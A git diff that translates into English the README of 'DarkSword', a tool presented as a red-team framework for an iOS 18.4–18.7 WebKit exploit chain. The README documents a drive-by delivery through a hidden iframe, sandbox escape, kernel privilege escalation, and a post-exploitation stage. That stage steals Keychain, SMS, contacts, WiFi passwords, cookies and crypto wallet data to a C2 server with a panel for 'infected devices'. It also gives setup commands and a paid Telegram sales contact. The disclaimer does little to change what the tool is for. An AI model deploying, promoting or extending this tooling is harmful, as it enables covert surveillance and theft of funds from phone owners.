@@ -1,53 +1,52 @@
 # DarkSword Red Team Framework
 
-DarkSword是一个基于iOS WebKit漏洞链的红队渗透测试框架，支持iOS 18.4 - 18.7版本的远程代码执行和权限提升。
+DarkSword is a red team penetration testing framework based on an iOS WebKit exploit chain, supporting Remote Code Execution (RCE) and Privilege Escalation for iOS versions 18.4 - 18.7.
 
-> **⚠️ 免责声明**：本工具仅用于授权的安全测试和研究目的。使用前请确保您拥有目标系统的合法授权。未经授权的使用可能违反法律法规。
+> **⚠️ Disclaimer**: This tool is for authorized security testing and research purposes only. Ensure you have legal authorization for the target system before use. Unauthorized use may violate laws and regulations.
 
-## 获取完整PRO项目
-最新版Coruna项目，请点击[最新版Coruna项目](https://github.com/coruna19980101/coruna-v2)，PRO版已二合一，最新版更新到26.5
+## Get Complete PRO Project
 
-如需获取完整PRO版本及技术支持，请联系Telegram：[https://t.me/xiangnan123456](https://t.me/xiangnan123456)（技术支持费用：30000U）
+To obtain the complete PRO version and technical support, please contact via Telegram: [https://t.me/xiangnan123456](https://t.me/xiangnan123456) <!--(Technical Support Fee: 5000 USDT)-->
 
-## 功能特性
+## Features
 
-### 漏洞利用能力
-| 能力 | 说明 |
+### Exploitation Capabilities
+| Capability | Description |
 |-----|------|
-| **远程代码执行** | 通过WebKit漏洞在iOS设备上执行任意JavaScript代码 |
-| **沙箱逃逸** | 突破iOS应用沙箱限制 |
-| **权限提升** | 获取root级别系统权限 |
-| **数据窃取** | 窃取iCloud数据、Keychain、照片、通讯录、短信等 |
-| **文件操作** | 访问和操作设备文件系统 |
+| **Remote Code Execution (RCE)** | Execute arbitrary JavaScript code on iOS devices via WebKit vulnerabilities |
+| **Sandbox Escape** | Break out of iOS application sandbox restrictions |
+| **Privilege Escalation** | Acquire root-level system privileges |
+| **Data Exfiltration** | Steal iCloud data, Keychain, photos, contacts, SMS, etc. |
+| **File Operations** | Access and manipulate the device file system |
 
-### 后台管理系统
-基于FastAPI + Vue 3构建的完整管理后台，提供：
+### Backend Management System
+A complete management backend built with FastAPI + Vue 3, providing:
 
-- **仪表盘**：实时统计和监控
-- **设备管理**：管理受感染的iOS设备
-- **访问日志**：记录设备访问记录
-- **命令执行**：向设备发送执行命令
-- **数据管理**：查看窃取的数据和文件
-- **用户管理**：管理员权限管理
+- **Dashboard**: Real-time statistics and monitoring
+- **Device Management**: Manage infected iOS devices
+- **Access Logs**: Record device access logs
+- **Command Execution**: Send execution commands to devices
+- **Data Management**: View exfiltrated data and files
+- **User Management**: Administrator privilege management
 
-## 系统展示
+## System Showcase
 
-### 首页仪表盘
-![首页](展示/首页.png)
+### Home Dashboard
+![Home](exhibit/首页.png)
 
-### 设备管理
-![设备管理](展示/设备管理.png)
+### Device Management
+![Device Management](exhibit/设备管理.png)
 
-### 访问日志
-![访问日志](展示/访问日志.png)
+### Access Logs
+![Access Logs](exhibit/访问日志.png)
 
-### 数据管理
-![数据管理](展示/数据管理.png)
+### Data Management
+![Data Management](exhibit/数据管理.png)
 
-### 命令执行
-![命令执行](展示/命令执行.png)
+### Command Execution
+![Command Execution](exhibit/命令执行.png)
 
-## 安装
+## Installation
 
 ```bash
 git clone https://github.com/coruna19980101/darksword.git
@@ -55,292 +54,295 @@ cd darksword
 pip install -e .
 ```
 
-## 快速使用
+## Quick Start
 
-### 启动漏洞服务器
+### Start Exploit Server
 ```bash
 darksword serve
 ```
 
-在iOS设备上通过Safari访问：`http://<你的IP>:8080/`
+Access via Safari on the iOS device: `http://<Your_IP>:8080/`
 
-### 启动管理后台
+### Start Management Backend
 ```bash
 cd admin
 python -m uvicorn main:app --host 0.0.0.0 --port 8000
 ```
 
-访问后台：`http://localhost:8000`
+Access backend: `http://localhost:8000`
 
-默认管理员账号：`admin` / `admin123`
+Default admin account: `admin` / `admin123`
 
-## CLI命令
+## CLI Commands
 
-| 命令 | 描述 |
+| Command | Description |
 |-----|------|
-| `darksword serve` | 启动漏洞交付HTTP服务器 |
-| `darksword sync` | 从GitHub同步payload文件 |
-| `darksword list` | 列出本地可用的payload |
-| `darksword info` | 显示漏洞链信息和CVE详情 |
-| `darksword sync-kexploit` | 同步内核漏洞文件（Objective-C） |
+| `darksword serve` | Start vulnerability delivery HTTP server |
+| `darksword sync` | Sync payload files from GitHub |
+| `darksword list` | List locally available payloads |
+| `darksword info` | Display exploit chain info and CVE details |
+| `darksword sync-kexploit` | Sync kernel exploit files (Objective-C) |
 
-### serve命令选项
+### serve Command Options
 
 ```bash
 darksword serve -H 0.0.0.0 -p 8080
 darksword serve -p 8443 --c2-host https://your-c2.com/payload
 ```
 
-- `-H, --host`: 监听地址（默认：0.0.0.0）
-- `-p, --port`: 监听端口（默认：8080）
-- `--c2-host`: 自定义C2服务器地址
-- `--redirect`: 漏洞利用后的重定向URL
+- `-H, --host`: Listening address (Default: 0.0.0.0)
+- `-p, --port`: Listening port (Default: 8080)
+- `--c2-host`: Custom C2 server address
+- `--redirect`: Redirect URL post-exploitation
 
-## 完整漏洞利用流程
+## Complete Exploit Flow
 
-### 阶段一：漏洞交付
+### Stage 1: Vulnerability Delivery
 
 ```
-iOS设备访问 http://<C2服务器IP>:8080/
+iOS Device accesses http://<C2_Server_IP>:8080/
         │
         ▼
 ┌───────────────────────────────┐
-│  index.html (着陆页)          │
-│  └─ 创建隐藏iframe            │
-│      └─ 加载 frame.html       │
+│  index.html (Landing Page)    │
+│  └─ Create hidden iframe      │
+│     └─ Load frame.html        │
 └───────────────────────────────┘
         │
         ▼
 ┌───────────────────────────────┐
 │  frame.html                   │
-│  └─ 动态注入 rce_loader.js    │
+│  └─ Dynamically inject        │
+│     rce_loader.js             │
 └───────────────────────────────┘
 ```
 
-### 阶段二：远程代码执行（RCE）
+### Stage 2: Remote Code Execution (RCE)
 
 ```
 ┌───────────────────────────────┐
-│  rce_loader.js               │
-│  ├─ 检测iOS版本              │
-│  │   ├─ iOS 18.6.x → 加载    │
-│  │   │   rce_worker_18.6.js  │
-│  │   │   rce_module_18.6.js  │
-│  │   └─ 其他版本 → 加载      │
-│  │       rce_worker_18.4.js  │
-│  │       rce_module.js       │
-│  ├─ 创建WebWorker            │
-│  ├─ 触发dlopen漏洞           │
-│  ├─ 执行RCE模块代码          │
-│  └─ 注入shellcode            │
+│  rce_loader.js                │
+│  ├─ Detect iOS Version        │
+│  │  ├─ iOS 18.6.x → Load      │
+│  │  │    rce_worker_18.6.js   │
+│  │  │    rce_module_18.6.js   │
+│  │  └─ Other versions → Load  │
+│  │       rce_worker_18.4.js   │
+│  │       rce_module.js        │
+│  ├─ Create WebWorker          │
+│  ├─ Trigger dlopen vuln       │
+│  ├─ Execute RCE module code   │
+│  └─ Inject shellcode          │
 └───────────────────────────────┘
         │
         ▼
 ┌───────────────────────────────┐
-│  rce_module.js /             │
-│  rce_module_18.6.js          │
-│  ├─ WebKit漏洞利用           │
-│  ├─ JIT引擎漏洞              │
-│  ├─ 获取代码执行权限          │
-│  └─ 执行任意JavaScript代码    │
+│  rce_module.js /              │
+│  rce_module_18.6.js           │
+│  ├─ WebKit exploitation       │
+│  ├─ JIT engine vulnerability  │
+│  ├─ Acquire code execution    │
+│  └─ Execute arbitrary JS code │
 └───────────────────────────────┘
 ```
 
-### 阶段三：沙箱逃逸
+### Stage 3: Sandbox Escape
 
 ```
 ┌───────────────────────────────┐
-│  sbx0_main_18.4.js /         │
-│  sbx1_main.js                │
-│  ├─ 利用沙箱漏洞             │
-│  ├─ 突破应用沙箱限制         │
-│  └─ 获取更高级别的文件访问   │
+│  sbx0_main_18.4.js /          │
+│  sbx1_main.js                 │
+│  ├─ Exploit sandbox vuln      │
+│  ├─ Break app sandbox limits  │
+│  └─ Acquire higher-level      │
+│     file access               │
 └───────────────────────────────┘
 ```
 
-### 阶段四：权限提升（PE）
+### Stage 4: Privilege Escalation (PE)
 
 ```
 ┌───────────────────────────────┐
-│  pe_main.js                  │
-│  ├─ 内核漏洞利用             │
-│  ├─ 绕过ASLR保护             │
-│  ├─ 利用KTRR漏洞             │
-│  ├─ 获取内核读写权限         │
-│  └─ 提升到root权限           │
+│  pe_main.js                   │
+│  ├─ Kernel exploitation       │
+│  ├─ Bypass ASLR protection    │
+│  ├─ Exploit KTRR vulnerability│
+│  ├─ Acquire kernel R/W access │
+│  └─ Escalate to root privs    │
 └───────────────────────────────┘
 ```
 
-### 阶段五：后漏洞利用（Post-Exploitation）
+### Stage 5: Post-Exploitation
 
 ```
 ┌───────────────────────────────┐
-│  post_exploit.js (新增)      │
-│  ├─ 自动数据窃取             │
-│  │   ├─ Keychain数据库       │
-│  │   ├─ 通讯录              │
-│  │   ├─ 短信                │
-│  │   ├─ 通话记录            │
-│  │   ├─ WiFi密码            │
-│  │   └─ Cookies             │
-│  ├─ 上传数据到C2服务器       │
-│  ├─ 命令轮询 (每5秒)        │
-│  │   └─ GET /cmd?device_uuid │
-│  └─ 执行命令并返回结果       │
-│      └─ POST /cmd_result     │
+│  post_exploit.js (New)        │
+│  ├─ Automated Data Exfil      │
+│  │  ├─ Keychain database      │
+│  │  ├─ Contacts               │
+│  │  ├─ SMS                    │
+│  │  ├─ Call History           │
+│  │  ├─ WiFi Passwords         │
+│  │  └─ Cookies                │
+│  ├─ Upload data to C2 server  │
+│  ├─ Command polling (Every 5s)│
+│  │  └─ GET /cmd?device_uuid   │
+│  └─ Execute cmd & return res  │
+│     └─ POST /cmd_result       │
 └───────────────────────────────┘
 ```
 
-### 完整流程图
+### Complete Flowchart
 
 ```
-iOS Safari访问漏洞链接
+iOS Safari accesses exploit link
         │
         ▼
 ┌───────────────────────────────┐     ┌───────────────────────┐
-│  1. index.html               │     │                       │
-│     └─ 加载 frame.html       │     │                       │
+│  1. index.html                │     │                       │
+│     └─ Load frame.html        │     │                       │
 └───────────────────────────────┘     │                       │
         │                             │                       │
         ▼                             │                       │
 ┌───────────────────────────────┐     │                       │
-│  2. rce_loader.js            │     │                       │
-│     └─ 根据iOS版本加载       │     │                       │
-│        RCE模块               │     │                       │
+│  2. rce_loader.js             │     │                       │
+│     └─ Load RCE module based  │     │                       │
+│        on iOS version         │     │                       │
 └───────────────────────────────┘     │                       │
         │                             │                       │
         ▼                             │                       │
 ┌───────────────────────────────┐     │                       │
-│  3. rce_module.js            │     │                       │
-│     └─ 获取远程代码执行权限   │     │                       │
+│  3. rce_module.js             │     │                       │
+│     └─ Acquire remote code    │     │                       │
+│        execution privileges   │     │                       │
 └───────────────────────────────┘     │                       │
         │                             │                       │
         ▼                             │                       │
 ┌───────────────────────────────┐     │                       │
-│  4. sbx_main.js              │     │                       │
-│     └─ 沙箱逃逸              │     │                       │
+│  4. sbx_main.js               │     │                       │
+│     └─ Sandbox escape         │     │                       │
 └───────────────────────────────┘     │                       │
         │                             │                       │
         ▼                             │                       │
 ┌───────────────────────────────┐     │                       │
-│  5. pe_main.js               │     │                       │
-│     └─ 权限提升到root        │     │                       │
+│  5. pe_main.js                │     │                       │
+│     └─ Escalate to root       │     │                       │
 └───────────────────────────────┘     │                       │
         │                             │                       │
         ▼                             │                       │
-┌───────────────────────────────┐     │   管理后台 (8000)     │
-│  6. post_exploit.js          │────▶│   ┌───────────────┐   │
-│     ├─ 自动窃取数据          │     │   │ 数据管理页面  │   │
-│     ├─ 上传到C2服务器        │     │   └───────────────┘   │
-│     └─ 命令轮询执行          │     │   ┌───────────────┐   │
-└───────────────────────────────┘     │   │ 设备管理页面  │   │
+┌───────────────────────────────┐     │   Management Backend  │
+│  6. post_exploit.js           │────▶│   ┌───────────────┐   │
+│     ├─ Auto exfiltrate data   │     │   │ Data Mgmt Tab │   │
+│     ├─ Upload to C2 server    │     │   └───────────────┘   │
+│     └─ Command polling/exec   │     │   ┌───────────────┐   │
+└───────────────────────────────┘     │   │ Device Mgmt   │   │
         │                             │   └───────────────┘   │
         ▼                             │   ┌───────────────┐   │
-┌───────────────────────────────┐     │   │ 命令执行页面  │   │
-│  C2服务器 (8080)             │     │   └───────────────┘   │
-│  ├─ /upload → 接收窃取数据   │     └───────────────────────┘
-│  ├─ /cmd → 返回待执行命令    │
-│  └─ /cmd_result → 接收结果   │
+┌───────────────────────────────┐     │   │ Cmd Execution │   │
+│  C2 Server (8080)             │     │   └───────────────┘   │
+│  ├─ /upload → Receive data    │     └───────────────────────┘
+│  ├─ /cmd → Return pending cmd │
+│  └─ /cmd_result → Receive res │
 └───────────────────────────────┘
 ```
 
-## 数据窃取流程详解
+## Data Exfiltration Flow Details
 
-### 窃取的数据类型
+### Exfiltrated Data Types
 
-| 数据类型 | 路径 | 说明 |
+| Data Type | Path | Description |
 |---------|------|------|
-| **Keychain数据库** | `/private/var/Keychains/keychain-2.db` | 系统密钥链，包含所有应用存储的密码、证书、密钥 |
-| **通讯录** | `/private/var/mobile/Library/AddressBook/AddressBook.sqlitedb` | 联系人信息 |
-| **短信** | `/private/var/mobile/Library/SMS/sms.db` | 短信记录 |
-| **通话记录** | `/private/var/mobile/Library/CallHistoryDB/CallHistory.storedata` | 通话历史 |
-| **WiFi密码** | `/private/var/preferences/com.apple.wifi.known-networks.plist` | 已连接WiFi密码 |
-| **Cookies** | `/private/var/mobile/Library/Cookies/Cookies.binarycookies` | 浏览器Cookie |
+| **Keychain DB** | `/private/var/Keychains/keychain-2.db` | System keychain, containing passwords, certs, and keys stored by all apps |
+| **Contacts** | `/private/var/mobile/Library/AddressBook/AddressBook.sqlitedb` | Contact information |
+| **SMS** | `/private/var/mobile/Library/SMS/sms.db` | SMS message records |
+| **Call History** | `/private/var/mobile/Library/CallHistoryDB/CallHistory.storedata` | Call logs |
+| **WiFi Passwords** | `/private/var/preferences/com.apple.wifi.known-networks.plist` | Saved WiFi passwords |
+| **Cookies** | `/private/var/mobile/Library/Cookies/Cookies.binarycookies` | Browser Cookies |
 
-### 数据上传流程
+### Data Upload Flow
 
 ```
-iOS设备本地文件
+Local files on iOS device
         │
         ▼
-读取文件内容
+Read file contents
         │
         ▼
-Base64编码
+Base64 encoding
         │
         ▼
-POST /upload (JSON格式)
+POST /upload (JSON format)
         │
         ▼
 {
-  "deviceUUID": "设备唯一标识",
-  "category": "数据类型(keychain/contacts/sms等)",
-  "path": "原始文件路径",
-  "description": "描述信息",
-  "data": "Base64编码的文件内容"
+  "deviceUUID": "Device unique ID",
+  "category": "Data type (keychain/contacts/sms, etc.)",
+  "path": "Original file path",
+  "description": "Description info",
+  "data": "Base64 encoded file content"
 }
         │
         ▼
-C2服务器存储到 exfil/ 目录
+C2 Server saves to exfil/ directory
         │
         ▼
-写入数据库 exfil_data 表
+Write to exfil_data table in DB
         │
         ▼
-管理后台展示数据列表
+Display data list in Management Backend
 ```
 
-## 命令执行流程详解
+## Command Execution Flow Details
 
-### 支持的命令类型
+### Supported Command Types
 
-| 命令 | 说明 | 参数 |
+| Command | Description | Parameters |
 |-----|------|------|
-| `wallet.scan <类型> <bundle_id>` | 扫描指定钱包 | 钱包类型、应用Bundle ID |
-| `file.read <路径>` | 读取文件内容 | 文件路径 |
-| `file.list <路径>` | 列出目录内容 | 目录路径 |
-| `system.info` | 获取系统信息 | 无 |
-| `keychain.dump` | 导出Keychain | 无 |
+| `wallet.scan <type> <bundle_id>` | Scan specified wallet | Wallet type, App Bundle ID |
+| `file.read <path>` | Read file content | File path |
+| `file.list <path>` | List directory contents | Directory path |
+| `system.info` | Get system info | None |
+| `keychain.dump` | Dump Keychain | None |
 
-### 命令执行流程
+### Command Execution Flow
 
 ```
-管理后台创建命令
+Create command in Management Backend
         │
         ▼
-写入 commands 表 (status=pending)
+Write to commands table (status=pending)
         │
         ▼
-iOS设备轮询 GET /cmd?device_uuid=xxx
+iOS device polls GET /cmd?device_uuid=xxx
         │
         ▼
-服务器返回待执行命令
+Server returns pending command
         │
         ▼
-iOS设备执行命令
+iOS device executes command
         │
         ▼
 POST /cmd_result
         │
         ▼
 {
-  "id": "命令ID",
-  "output": "命令执行输出",
+  "id": "Command ID",
+  "output": "Command execution output",
   "status": "completed/failed"
 }
         │
         ▼
-更新 commands 表状态
+Update status in commands table
         │
         ▼
-管理后台展示执行结果
+Display execution result in Management Backend
 ```
 
-## 支持的数字钱包
+## Supported Digital Wallets
 
-### Keychain存储（高可行性）
+### Keychain Storage (High Feasibility)
 
-| 钱包 | Bundle ID | 区块链 |
+| Wallet | Bundle ID | Blockchain |
 |-----|-----------|-------|
 | MetaMask | io.metamask | Ethereum/BSC/Polygon |
 | Trust Wallet | com.trustwallet.app | Multi-chain |
@@ -349,9 +351,9 @@ POST /cmd_result
 | TokenPocket | com.tokenpocket.wallet | Multi-chain |
 | AlphaWallet | io.stormbird.wallet | Ethereum |
 
-### 沙箱存储（中等可行性）
+### Sandbox Storage (Medium Feasibility)
 
-| 钱包 | Bundle ID | 区块链 |
+| Wallet | Bundle ID | Blockchain |
 |-----|-----------|-------|
 | MathWallet | com.mathwallet | Multi-chain |
 | TronLink | org.tronlink.wallet | Tron |
@@ -362,211 +364,211 @@ POST /cmd_result
 | Keplr | com.keplr.wallet | Cosmos |
 | Cosmostation | com.cosmostation.wallet | Cosmos |
 
-## 项目结构
+## Project Structure
 
 ```
 DarkSword/
-├── admin/                    # 管理后台
-│   ├── frontend/            # Vue 3前端
+├── admin/                    # Management Backend
+│   ├── frontend/            # Vue 3 Frontend
 │   │   ├── src/
-│   │   │   ├── views/       # 页面组件
-│   │   │   │   ├── Dashboard.vue      # 仪表盘
-│   │   │   │   ├── Devices.vue        # 设备管理
-│   │   │   │   ├── DeviceDetail.vue   # 设备详情
-│   │   │   │   ├── Logs.vue           # 访问日志
-│   │   │   │   ├── Exfil.vue          # 数据管理
-│   │   │   │   ├── Wallets.vue        # 数字钱包
-│   │   │   │   ├── Keychain.vue       # Keychain查看器
-│   │   │   │   ├── WiFi.vue           # WiFi密码
-│   │   │   │   ├── Contacts.vue       # 通讯录
-│   │   │   │   ├── SMS.vue            # 短信记录
-│   │   │   │   ├── Calls.vue          # 通话记录
-│   │   │   │   ├── Photos.vue         # 照片管理
-│   │   │   │   ├── FileBrowser.vue    # 文件浏览器
-│   │   │   │   ├── CommandHistory.vue # 命令历史
-│   │   │   │   ├── CommandScripts.vue # 命令脚本
-│   │   │   │   ├── Settings.vue       # 系统设置
-│   │   │   │   ├── Audit.vue          # 审计日志
-│   │   │   │   ├── Notifications.vue  # 通知中心
-│   │   │   │   └── Users.vue          # 用户管理
-│   │   │   ├── stores/      # Pinia状态管理
-│   │   │   ├── utils/       # 工具函数
-│   │   │   ├── router/      # 路由配置
-│   │   │   └── App.vue      # 主应用组件
+│   │   │   ├── views/       # Page Components
+│   │   │   │   ├── Dashboard.vue      # Dashboard
+│   │   │   │   ├── Devices.vue        # Device Mgmt
+│   │   │   │   ├── DeviceDetail.vue   # Device Details
+│   │   │   │   ├── Logs.vue           # Access Logs
+│   │   │   │   ├── Exfil.vue          # Data Mgmt
+│   │   │   │   ├── Wallets.vue        # Digital Wallets
+│   │   │   │   ├── Keychain.vue       # Keychain Viewer
+│   │   │   │   ├── WiFi.vue           # WiFi Passwords
+│   │   │   │   ├── Contacts.vue       # Contacts
+│   │   │   │   ├── SMS.vue            # SMS Records
+│   │   │   │   ├── Calls.vue          # Call Logs
+│   │   │   │   ├── Photos.vue         # Photo Mgmt
+│   │   │   │   ├── FileBrowser.vue    # File Browser
+│   │   │   │   ├── CommandHistory.vue # Command History
+│   │   │   │   ├── CommandScripts.vue # Command Scripts
+│   │   │   │   ├── Settings.vue       # System Settings
+│   │   │   │   ├── Audit.vue          # Audit Logs
+│   │   │   │   ├── Notifications.vue  # Notifications
+│   │   │   │   └── Users.vue          # User Mgmt
+│   │   │   ├── stores/      # Pinia State Mgmt
+│   │   │   ├── utils/       # Utility Functions
+│   │   │   ├── router/      # Router Config
+│   │   │   └── App.vue      # Main App Component
 │   │   └── package.json
-│   ├── routers/             # FastAPI路由
-│   │   ├── auth.py          # 认证路由
-│   │   ├── logs.py          # 日志路由
-│   │   ├── devices.py       # 设备路由
-│   │   ├── exfil.py         # 数据窃取路由
-│   │   ├── wallets.py       # 钱包路由
-│   │   ├── commands.py      # 命令路由
-│   │   ├── settings.py      # 设置路由
-│   │   ├── audit.py         # 审计路由
-│   │   └── notifications.py # 通知路由
-│   ├── main.py              # 后端入口
-│   ├── auth.py              # 认证模块
-│   ├── database.py          # 数据库模型
-│   └── schemas.py           # Pydantic模型
-├── darksword/               # Python核心模块
-│   ├── cli.py               # CLI入口
-│   ├── server.py            # HTTP服务器
-│   ├── payloads.py          # Payload管理
-│   └── config.py            # 配置管理
-├── payloads/                # Web漏洞payload
-│   ├── index.html           # 着陆页
-│   ├── frame.html           # 隐藏iframe
-│   ├── rce_loader.js        # RCE加载器
-│   ├── rce_module.js        # RCE模块(iOS 18.4-18.5)
-│   ├── rce_module_18.6.js   # RCE模块(iOS 18.6+)
-│   ├── rce_worker_18.4.js   # WebWorker(iOS 18.4-18.5)
-│   ├── rce_worker_18.6.js   # WebWorker(iOS 18.6+)
-│   ├── sbx0_main_18.4.js    # 沙箱逃逸
-│   ├── sbx1_main.js         # 沙箱逃逸
-│   ├── pe_main.js           # 权限提升
-│   └── post_exploit.js      # 后漏洞利用(新增)
-├── kexploit/                # 内核漏洞文件
-├── templates/               # 着陆页模板
-├── exfil/                   # 窃取数据存储目录
-├── 展示/                    # 系统截图
-├── darksword.db             # SQLite数据库
+│   ├── routers/             # FastAPI Routers
+│   │   ├── auth.py          # Auth router
+│   │   ├── logs.py          # Logs router
+│   │   ├── devices.py       # Devices router
+│   │   ├── exfil.py         # Exfil router
+│   │   ├── wallets.py       # Wallets router
+│   │   ├── commands.py      # Commands router
+│   │   ├── settings.py      # Settings router
+│   │   ├── audit.py         # Audit router
+│   │   └── notifications.py # Notifications router
+│   ├── main.py              # Backend entry point
+│   ├── auth.py              # Auth module
+│   ├── database.py          # Database models
+│   └── schemas.py           # Pydantic models
+├── darksword/               # Python Core Module
+│   ├── cli.py               # CLI entry point
+│   ├── server.py            # HTTP server
+│   ├── payloads.py          # Payload management
+│   └── config.py            # Config management
+├── payloads/                # Web Exploit Payloads
+│   ├── index.html           # Landing page
+│   ├── frame.html           # Hidden iframe
+│   ├── rce_loader.js        # RCE loader
+│   ├── rce_module.js        # RCE module (iOS 18.4-18.5)
+│   ├── rce_module_18.6.js   # RCE module (iOS 18.6+)
+│   ├── rce_worker_18.4.js   # WebWorker (iOS 18.4-18.5)
+│   ├── rce_worker_18.6.js   # WebWorker (iOS 18.6+)
+│   ├── sbx0_main_18.4.js    # Sandbox escape
+│   ├── sbx1_main.js         # Sandbox escape
+│   ├── pe_main.js           # Privilege escalation
+│   └── post_exploit.js      # Post-exploitation (New)
+├── kexploit/                # Kernel exploit files
+├── templates/               # Landing page templates
+├── exfil/                   # Stolen data storage directory
+├── exhibit/                     # System Screenshots
+├── darksword.db             # SQLite database
 ├── pyproject.toml
 └── README.md
 ```
 
-## 数据库表结构
+## Database Table Structures
 
-### devices（设备表）
-| 字段 | 类型 | 说明 |
+### devices
+| Field | Type | Description |
 |-----|------|------|
-| id | INTEGER | 主键 |
-| device_uuid | VARCHAR(100) | 设备唯一标识 |
-| first_seen | DATETIME | 首次出现时间 |
-| last_seen | DATETIME | 最后出现时间 |
-| ip | VARCHAR(50) | IP地址 |
-| user_agent | VARCHAR(500) | 用户代理 |
-| status | VARCHAR(20) | 状态(active/offline) |
-| os_version | VARCHAR(50) | iOS版本 |
-| device_model | VARCHAR(100) | 设备型号 |
-| chipset | VARCHAR(100) | 芯片型号 |
-| jailbroken | VARCHAR(10) | 越狱状态 |
-| exploit_status | VARCHAR(20) | 漏洞利用状态 |
-| last_command_time | DATETIME | 最后命令时间 |
+| id | INTEGER | Primary Key |
+| device_uuid | VARCHAR(100) | Device Unique ID |
+| first_seen | DATETIME | First Seen Time |
+| last_seen | DATETIME | Last Seen Time |
+| ip | VARCHAR(50) | IP Address |
+| user_agent | VARCHAR(500) | User Agent |
+| status | VARCHAR(20) | Status (active/offline) |
+| os_version | VARCHAR(50) | iOS Version |
+| device_model | VARCHAR(100) | Device Model |
+| chipset | VARCHAR(100) | Chipset |
+| jailbroken | VARCHAR(10) | Jailbreak Status |
+| exploit_status | VARCHAR(20) | Exploit Status |
+| last_command_time | DATETIME | Last Command Time |
 
-### logs（日志表）
-| 字段 | 类型 | 说明 |
+### logs
+| Field | Type | Description |
 |-----|------|------|
-| id | INTEGER | 主键 |
-| timestamp | DATETIME | 时间戳 |
-| ip | VARCHAR(50) | IP地址 |
-| method | VARCHAR(10) | 请求方法 |
-| path | VARCHAR(500) | 请求路径 |
-| status_code | INTEGER | 状态码 |
-| content_length | INTEGER | 内容长度 |
-| user_agent | VARCHAR(500) | 用户代理 |
-| log_type | VARCHAR(20) | 日志类型(ios/request/exfil) |
-| device_uuid | VARCHAR(100) | 设备UUID |
+| id | INTEGER | Primary Key |
+| timestamp | DATETIME | Timestamp |
+| ip | VARCHAR(50) | IP Address |
+| method | VARCHAR(10) | Request Method |
+| path | VARCHAR(500) | Request Path |
+| status_code | INTEGER | Status Code |
+| content_length | INTEGER | Content Length |
+| user_agent | VARCHAR(500) | User Agent |
+| log_type | VARCHAR(20) | Log Type (ios/request/exfil) |
+| device_uuid | VARCHAR(100) | Device UUID |
 
-### exfil_data（窃取数据表）
-| 字段 | 类型 | 说明 |
+### exfil_data
+| Field | Type | Description |
 |-----|------|------|
-| id | INTEGER | 主键 |
-| device_uuid | VARCHAR(100) | 设备UUID |
-| category | VARCHAR(50) | 数据类别(keychain/contacts/sms等) |
-| path | VARCHAR(500) | 原始路径 |
-| description | VARCHAR(200) | 描述 |
-| file_path | VARCHAR(500) | 本地存储路径 |
-| file_size | INTEGER | 文件大小 |
-| uploaded_at | DATETIME | 上传时间 |
+| id | INTEGER | Primary Key |
+| device_uuid | VARCHAR(100) | Device UUID |
+| category | VARCHAR(50) | Data Category (keychain/contacts, etc.) |
+| path | VARCHAR(500) | Original Path |
+| description | VARCHAR(200) | Description |
+| file_path | VARCHAR(500) | Local Storage Path |
+| file_size | INTEGER | File Size |
+| uploaded_at | DATETIME | Upload Time |
 
-### commands（命令表）
-| 字段 | 类型 | 说明 |
+### commands
+| Field | Type | Description |
 |-----|------|------|
-| id | INTEGER | 主键 |
-| device_uuid | VARCHAR(100) | 设备UUID |
-| command | TEXT | 命令内容 |
-| status | VARCHAR(20) | 状态(pending/executing/completed/failed) |
-| output | TEXT | 执行输出 |
-| created_at | DATETIME | 创建时间 |
-| executed_at | DATETIME | 执行时间 |
+| id | INTEGER | Primary Key |
+| device_uuid | VARCHAR(100) | Device UUID |
+| command | TEXT | Command Content |
+| status | VARCHAR(20) | Status (pending/exec/completed/failed) |
+| output | TEXT | Execution Output |
+| created_at | DATETIME | Creation Time |
+| executed_at | DATETIME | Execution Time |
 
-## API接口列表
+## API Endpoint List
 
-### 认证接口
-| 方法 | 路径 | 说明 |
+### Authentication
+| Method | Path | Description |
 |-----|------|------|
-| POST | `/api/auth/login` | 用户登录 |
+| POST | `/api/auth/login` | User login |
 
-### 日志接口
-| 方法 | 路径 | 说明 |
+### Logs
+| Method | Path | Description |
 |-----|------|------|
-| GET | `/api/logs` | 获取日志列表 |
-| GET | `/api/logs/stats` | 获取统计数据 |
-| DELETE | `/api/logs/batch` | 批量删除 |
-| DELETE | `/api/logs/clear` | 清空日志 |
+| GET | `/api/logs` | Get logs list |
+| GET | `/api/logs/stats` | Get statistics |
+| DELETE | `/api/logs/batch` | Batch delete |
+| DELETE | `/api/logs/clear` | Clear logs |
 
-### 设备接口
-| 方法 | 路径 | 说明 |
+### Devices
+| Method | Path | Description |
 |-----|------|------|
-| GET | `/api/devices` | 获取设备列表 |
-| GET | `/api/devices/{uuid}` | 获取设备详情 |
-| GET | `/api/devices/{uuid}/logs` | 获取设备日志 |
-| GET | `/api/devices/{uuid}/exfil` | 获取设备窃取数据 |
-| DELETE | `/api/devices/{uuid}` | 删除设备 |
+| GET | `/api/devices` | Get devices list |
+| GET | `/api/devices/{uuid}` | Get device details |
+| GET | `/api/devices/{uuid}/logs` | Get device logs |
+| GET | `/api/devices/{uuid}/exfil` | Get device exfil data |
+| DELETE | `/api/devices/{uuid}` | Delete device |
 
-### 数据窃取接口
-| 方法 | 路径 | 说明 |
+### Data Exfiltration
+| Method | Path | Description |
 |-----|------|------|
-| GET | `/api/exfil` | 获取窃取数据列表 |
-| GET | `/api/exfil/{id}` | 获取数据详情 |
-| GET | `/api/exfil/{id}/download` | 下载文件 |
-| DELETE | `/api/exfil/{id}` | 删除数据 |
-| GET | `/api/exfil/keychain` | Keychain数据 |
-| GET | `/api/exfil/wifi` | WiFi数据 |
-| GET | `/api/exfil/contacts` | 通讯录 |
-| GET | `/api/exfil/sms` | 短信 |
-| GET | `/api/exfil/calls` | 通话记录 |
-| GET | `/api/exfil/photos` | 照片 |
-| GET | `/api/exfil/files` | 文件 |
+| GET | `/api/exfil` | Get exfil data list |
+| GET | `/api/exfil/{id}` | Get data details |
+| GET | `/api/exfil/{id}/download` | Download file |
+| DELETE | `/api/exfil/{id}` | Delete data |
+| GET | `/api/exfil/keychain` | Keychain data |
+| GET | `/api/exfil/wifi` | WiFi data |
+| GET | `/api/exfil/contacts` | Contacts |
+| GET | `/api/exfil/sms` | SMS |
+| GET | `/api/exfil/calls` | Call history |
+| GET | `/api/exfil/photos` | Photos |
+| GET | `/api/exfil/files` | Files |
 
-### 钱包接口
-| 方法 | 路径 | 说明 |
+### Wallets
+| Method | Path | Description |
 |-----|------|------|
-| GET | `/api/wallets/types` | 获取钱包类型 |
-| GET | `/api/wallets` | 获取钱包数据 |
-| GET | `/api/wallets/stats` | 统计信息 |
-| GET | `/api/wallets/{id}` | 钱包详情 |
